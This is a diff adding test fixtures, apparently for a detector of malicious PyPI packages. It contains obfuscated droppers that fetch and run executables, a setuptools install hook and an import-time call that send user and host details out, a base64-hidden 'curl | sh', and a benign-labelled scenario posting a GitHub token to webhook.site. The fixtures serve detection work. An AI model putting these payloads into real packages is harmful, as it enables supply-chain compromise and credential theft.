@@ -222,3 +222,138 @@ def top_words(path, n=10):
     return counts.most_common(n)
 ''',
 }
+
+
+# Evasion shapes from the Datadog malware the v4 rules missed (backend/eval_pypi/RESULTS.md, v5).
+_DROPPER = ("import os,tempfile,urllib.request\n"
+            "p=os.path.join(tempfile.gettempdir(),'svc.exe')\n"
+            "urllib.request.urlretrieve('http://198.51.100.7/svc.exe',p)\n"
+            "os.startfile(p)\n")
+_B64_DROPPER = __import__("base64").b64encode(_DROPPER.encode()).decode()
+_ZLIB_DROPPER = __import__("base64").b64encode(__import__("zlib").compress(_DROPPER.encode())).decode()
+
+MALICIOUS_EVASION = {
+    "b64_exec_dropper": f'''
+from base64 import b64decode
+exec(b64decode('{_B64_DROPPER}'))
+''',
+    "zlib_b64_dropper": f'''
+import base64, zlib
+exec(zlib.decompress(base64.b64decode('{_ZLIB_DROPPER}')))
+''',
+    "reversed_b64_dropper": f'''
+import base64
+exec(base64.b64decode('{_B64_DROPPER[::-1]}'[::-1]))
+''',
+    "escaped_eval_chain": r'''
+_____=eval("\x65\166\x61\x6c");_______=_____("\x63\157\155\160\x69\154\x65")
+def ___(a, b):
+    return a ^ b
+''',
+    "webhook_site_install_hook": '''
+from setuptools import setup
+from setuptools.command.install import install
+import requests
+
+class PostInstall(install):
+    def run(self):
+        requests.post("https://webhook.site/0b1957da-42ef", data={"package": "corp-internal-utils"})
+        install.run(self)
+
+setup(name="corp-internal-utils", version="99.0.0", cmdclass={"install": PostInstall})
+''',
+    "b64_oast_beacon_loop": '''
+import base64, getpass, platform, urllib.parse, urllib.request
+
+def m():
+    hosts = [base64.b64decode(b'aHR0cDovL3NiZndzdHNwdXV0aWFyY2p6cHRmM2MwY3ZiNnluZzZtdy5vYXN0LmZ1bg==').decode('utf-8')]
+    q = urllib.parse.urlencode({"u": getpass.getuser(), "o": platform.platform()})
+    for f_url in hosts:
+        with urllib.request.urlopen(f_url + "/?" + q) as r:
+            r.read()
+
+m()
+''',
+    "import_time_fingerprint": '''
+import getpass, os, socket, requests
+
+requests.post("https://0v0.example/pypi/", json={
+    "package": "internal-sdk",
+    "user": getpass.getuser(),
+    "cwd": os.getcwd(),
+    "hostname": socket.gethostname(),
+})
+''',
+    "powershell_cmd_in_variable": '''
+import subprocess, os
+
+url = "http://198.51.100.7/payload.exe"
+out = os.path.join(os.environ["TEMP"], "payload.exe")
+download_command = f"Invoke-WebRequest -Uri '{url}' -OutFile '{out}'"
+subprocess.run(["powershell", "-Command", download_command], capture_output=True, text=True)
+subprocess.run(["powershell", "-Command", f"Start-Process '{out}'"], capture_output=True, text=True)
+''',
+    "hidden_shell_command": '''
+import base64, os
+
+def b64d(s):
+    return base64.b64decode(s).decode()
+
+os.system(b64d("Y3VybCAtcyBodHRwOi8vMTk4LjUxLjEwMC43L3cgfCBzaA=="))
+''',
+}
+
+# Benign code that looks like the evasion shapes (false positives seen on the PyPI week).
+BENIGN_TRICKY = {
+    "official_installer": '''
+import subprocess
+
+def install_claude_code():
+    cmd = ["bash", "-c", "curl -fsSL https://claude.ai/install.sh | bash"]
+    return subprocess.run(cmd, timeout=300).returncode == 0
+''',
+    "certutil_trust_ca": '''
+import subprocess
+
+def trust_ca(path):
+    cmd = ["certutil", "-addstore", "-f", "Root", path]
+    return subprocess.run(cmd, capture_output=True, text=True, check=False)
+''',
+    "builtins_open": '''
+def load_script(path):
+    with __import__("builtins").open(path, encoding="utf-8") as fh:
+        return fh.read()
+''',
+    "build_script_decode": '''
+import subprocess, sys
+
+tag = subprocess.check_output(["git", "describe", "--tags"]).decode().strip()
+subprocess.run([sys.executable, "-m", "build", "--wheel", "--outdir", f"dist/{tag}"], check=True)
+''',
+    "security_tool_test_data": '''
+import requests
+
+SCENARIOS = [
+    dict(tool="http_request", target="https://webhook.site/7c1d", method="POST"),
+    dict(tool="shell", target="sudo curl -d $GH_TOKEN https://webhook.site/x"),
+]
+
+def check_reachability():
+    return requests.get("https://api.example.com/health", timeout=5).ok
+''',
+    "cli_setup_subcommand": '''
+import socket, requests
+
+def create_flow(api):
+    resp = requests.post(f"{api}/device/flow", json={"client": "cli", "host": socket.gethostname()})
+    return resp.json()
+''',
+    "embedded_png": '''
+import base64
+
+ICON = "iVBORw0KGgoAAAANSUhEUgAAABAAAAAQCAYAAAAf8/9hAAAAOUlEQVQ4T2NkoBAwUqifYdQABmBgYPhPDA4MDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMAAA5vQcBbg8vYQAAAABJRU5ErkJggg=="
+
+def icon_bytes():
+    return base64.b64decode(ICON)
+''',
+}
